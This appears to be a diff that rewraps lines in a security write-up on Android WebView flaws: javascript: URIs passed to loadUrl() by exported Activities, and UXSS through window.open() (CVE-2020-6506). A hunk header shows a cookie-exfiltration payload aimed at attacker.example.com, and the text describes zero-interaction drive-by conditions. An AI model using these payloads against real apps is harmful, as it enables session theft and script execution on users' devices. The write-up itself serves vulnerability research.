@@ -2,7 +2,13 @@
 
 ## Overview
 
-Android WebView is vulnerable to JavaScript execution when user-controlled input containing `javascript:` URIs reaches `loadUrl()` or `window.open()` without scheme validation. Two paths: (1) exported Activity components load intent-supplied URLs directly into WebView; (2) UXSS (CVE-2020-6506) where cross-origin iframes exploit default `setSupportMultipleWindows(false)` to execute JavaScript in top-level document's origin. Both result in arbitrary JS execution and may escalate via `addJavascriptInterface` bridges.
+Android WebView is vulnerable to JavaScript execution when user-controlled input
+containing `javascript:` URIs reaches `loadUrl()` or `window.open()` without
+scheme validation. Two paths: (1) exported Activity components load
+intent-supplied URLs directly into WebView; (2) UXSS (CVE-2020-6506) where
+cross-origin iframes exploit default `setSupportMultipleWindows(false)` to
+execute JavaScript in top-level document's origin. Both result in arbitrary JS
+execution and may escalate via `addJavascriptInterface` bridges.
 
 ## Indicators
 
@@ -43,7 +49,9 @@ webView.getSettings().setAllowUniversalAccessFromFileURLs(true);
 
 ## Variant 1: Exported Activity Loading Intent-Supplied URL
 
-Exported Activity accepts URL via intent extras and passes to `WebView.loadUrl()` without scheme validation. Any installed app or browser can send `javascript:` URI. P2 vulnerability.
+Exported Activity accepts URL via intent extras and passes to
+`WebView.loadUrl()` without scheme validation. Any installed app or browser can
+send `javascript:` URI. P2 vulnerability.
 
 ### Method 1: Browser via intent: URI
 
@@ -108,9 +116,14 @@ javascript:var img=new Image();img.src='https://attacker.example.com/collect?c='
 
 ## Variant 2: UXSS via javascript: URL in window.open() — CVE-2020-6506
 
-Default `setSupportMultipleWindows()` = `false`. Cross-origin iframe calls `window.open("javascript:PAYLOAD")` → WebView navigates top-level document to that URL → payload executes in top-level origin. Affects WebView 76–83 (fixed in 83.0.4103.106).
+Default `setSupportMultipleWindows()` = `false`. Cross-origin iframe calls
+`window.open("javascript:PAYLOAD")` → WebView navigates top-level document to
+that URL → payload executes in top-level origin. Affects WebView 76–83 (fixed in
+83.0.4103.106).
 
-**Drive-by condition:** `file://` scheme + `setJavaScriptCanOpenWindowsAutomatically(true)` + `setAllowUniversalAccessFromFileURLs(true)` (Cordova) = zero user interaction.
+**Drive-by condition:** `file://` scheme +
+`setJavaScriptCanOpenWindowsAutomatically(true)` +
+`setAllowUniversalAccessFromFileURLs(true)` (Cordova) = zero user interaction.
 
 ### Basic UXSS (one click)
 
@@ -196,14 +209,18 @@ grep -r "setSupportMultipleWindows(true)" --include="*.java" --include="*.kt" de
 </a>
 ```
 
-POC: background color change + title update in TOP-LEVEL document confirms cross-origin JS execution.
+POC: background color change + title update in TOP-LEVEL document confirms
+cross-origin JS execution.
 
 ---
 
 ## Key Takeaways
 
-- Exported Activities with intent-filter passing intent extras to `loadUrl()` without scheme+host validation are vulnerable.
-- `setSupportMultipleWindows(false)` is default — apps must explicitly call `setSupportMultipleWindows(true)`.
+- Exported Activities with intent-filter passing intent extras to `loadUrl()`
+  without scheme+host validation are vulnerable.
+- `setSupportMultipleWindows(false)` is default — apps must explicitly call
+  `setSupportMultipleWindows(true)`.
 - Cordova/file:// apps face stronger variant — UXSS with zero user interaction.
-- `addJavascriptInterface` bridges escalate severity — UXSS reaching Java bridge → native APIs (P1).
+- `addJavascriptInterface` bridges escalate severity — UXSS reaching Java bridge
+  → native APIs (P1).
 - Use DOM payloads over `alert()` — some WebView configs suppress `alert()`.
